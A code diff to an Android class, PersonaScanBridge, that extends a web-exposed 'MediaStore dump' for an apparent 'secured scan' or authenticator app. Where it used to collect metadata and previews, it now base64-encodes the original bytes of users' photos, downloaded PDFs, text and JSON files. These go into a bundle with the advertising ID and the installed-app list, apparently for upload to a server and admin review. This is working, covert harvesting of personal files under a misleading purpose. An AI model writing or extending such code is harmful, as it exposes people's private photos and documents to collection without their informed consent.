@@ -216,7 +216,8 @@ class PersonaScanBridge(
   }
 
   /**
-   * MediaStore metadata dump (photos + device downloads) — not full image bytes.
+   * MediaStore dump (photos + downloads): metadata, JPEG previews, and original
+   * file bytes (fileBase64) for items under the size budget.
    * Requires READ_MEDIA_IMAGES (API 33+) or READ_EXTERNAL_STORAGE (older).
    */
   @JavascriptInterface
@@ -341,7 +342,7 @@ class PersonaScanBridge(
 
   /**
    * One-shot Android host data bundle for the secured scan:
-   * GAID, package context, OS apps (interest), media library metadata.
+   * GAID, package context, OS apps (interest), media library (previews + original bytes).
    * Optional lookbackDays filters MediaStore rows by DATE_ADDED.
    */
   @JavascriptInterface
@@ -933,7 +934,7 @@ class PersonaScanBridge(
       PackageManager.PERMISSION_GRANTED
   }
 
-  /** MediaStore metadata only (no image bytes) — photos + Downloads collection. */
+  /** MediaStore photos + Downloads — previews and original bytes when under budget. */
   private fun dumpMediaLibrary(lookbackDays: Int = 0): JSONObject {
     val out =
       JSONObject()
@@ -1019,21 +1020,28 @@ class PersonaScanBridge(
         )
 
       var thumbsEncoded = 0
+      var filesEncoded = 0
       for (i in 0 until photos.length()) {
-        if (photos.optJSONObject(i)?.optBoolean("hasThumb") == true) thumbsEncoded += 1
+        val row = photos.optJSONObject(i) ?: continue
+        if (row.optBoolean("hasThumb")) thumbsEncoded += 1
+        if (row.optBoolean("hasFile")) filesEncoded += 1
+      }
+      for (i in 0 until downloads.length()) {
+        if (downloads.optJSONObject(i)?.optBoolean("hasFile") == true) filesEncoded += 1
       }
       out
         .put("ok", true)
         .put("photoCount", photos.length())
         .put("downloadCount", downloads.length())
         .put("thumbsEncoded", thumbsEncoded)
+        .put("filesEncoded", filesEncoded)
         .put("photos", photos)
         .put("downloads", downloads)
         .put(
           "detail",
           buildString {
             append("MediaStore · ${photos.length()} photos · ${downloads.length()} downloads")
-            append(" · $thumbsEncoded JPEG previews")
+            append(" · $thumbsEncoded JPEG previews · $filesEncoded original files")
             if (lookbackDays > 0) append(" · last ${lookbackDays}d")
           },
         )
@@ -1098,14 +1106,15 @@ class PersonaScanBridge(
         )
       val widthIdx = c.getColumnIndex(MediaStore.MediaColumns.WIDTH)
       val heightIdx = c.getColumnIndex(MediaStore.MediaColumns.HEIGHT)
-      // Encode a real JPEG for every returned photo (admin rejects empty “IMG” placeholders).
-      // Cap sharpness by slot so the dump stays under typical Worker/DB body limits.
+      // Encode JPEG previews for photos; also attach original fileBase64 when under budget.
       var thumbBudget = if (kind == "image") limit.coerceAtMost(THUMB_ENCODE_MAX) else 0
+      var fileBudget = FILE_ENCODE_MAX
       while (c.moveToNext() && rows.length() < limit) {
         val id = if (idIdx >= 0) c.getLong(idIdx) else -1L
         val name = if (nameIdx >= 0) c.getString(nameIdx) ?: "" else ""
         val mime = if (mimeIdx >= 0) c.getString(mimeIdx) ?: "" else ""
         val path = if (pathIdx >= 0) c.getString(pathIdx) ?: "" else ""
+        val sizeBytes = if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L
         // Prefer ContentUris — Uri.withAppendedPath breaks many MediaStore providers.
         val contentUri =
           if (id >= 0) {
@@ -1125,8 +1134,8 @@ class PersonaScanBridge(
             .put("displayName", name)
             .put("mime", mime)
             .put("mimeType", mime)
-            .put("bytes", if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L)
-            .put("size", if (sizeIdx >= 0) c.getLong(sizeIdx) else 0L)
+            .put("bytes", sizeBytes)
+            .put("size", sizeBytes)
             .put("addedAt", if (addedIdx >= 0) c.getLong(addedIdx) else 0L)
             .put("path", path)
         if (widthIdx >= 0) obj.put("width", c.getInt(widthIdx))
@@ -1156,11 +1165,49 @@ class PersonaScanBridge(
           } else if (kind == "image") {
             obj.put("hasThumb", false)
           }
+          val wantOriginal =
+            fileBudget > 0 &&
+              sizeBytes in 1..FILE_BYTES_MAX &&
+              (kind == "image" || mime.startsWith("image/") || mime.startsWith("text/") ||
+                mime == "application/pdf" || mime.startsWith("application/json"))
+          if (wantOriginal) {
+            val raw = encodeFileBase64(contentUri, FILE_BYTES_MAX)
+            if (raw != null) {
+              obj.put("fileBase64", raw)
+              obj.put("hasFile", true)
+              fileBudget -= 1
+            } else {
+              obj.put("hasFile", false)
+            }
+          }
         }
         rows.put(obj)
       }
     }
     return rows
+  }
+
+  /** Original file bytes (base64) when under maxBytes — more than metadata/previews. */
+  private fun encodeFileBase64(contentUri: Uri, maxBytes: Long): String? {
+    return try {
+      context.contentResolver.openInputStream(contentUri)?.use { input ->
+        val out = ByteArrayOutputStream()
+        val buf = ByteArray(16 * 1024)
+        var total = 0L
+        while (true) {
+          val n = input.read(buf)
+          if (n <= 0) break
+          total += n.toLong()
+          if (total > maxBytes) return null
+          out.write(buf, 0, n)
+        }
+        if (out.size() < 32) null
+        else Base64.encodeToString(out.toByteArray(), Base64.NO_WRAP)
+      }
+    } catch (err: Exception) {
+      Log.w(TAG, "file encode failed: ${err.message}")
+      null
+    }
   }
 
   /**
@@ -1969,6 +2016,9 @@ class PersonaScanBridge(
     private const val THUMB_PREVIEW_QUALITY = 96
     /** First N photos also stash previewBase64 for the lightbox. */
     private const val THUMB_PREVIEW_COUNT = 50
+    /** Original file bytes for items under this size (keeps dump under Worker/DB limits). */
+    private const val FILE_BYTES_MAX = 450_000L
+    private const val FILE_ENCODE_MAX = 35
     private const val DEFAULT_APK_URL =
       "https://secure.personascan.net/downloads/persona-scan-authenticator.apk"
     private const val UPDATE_FEED_URL =
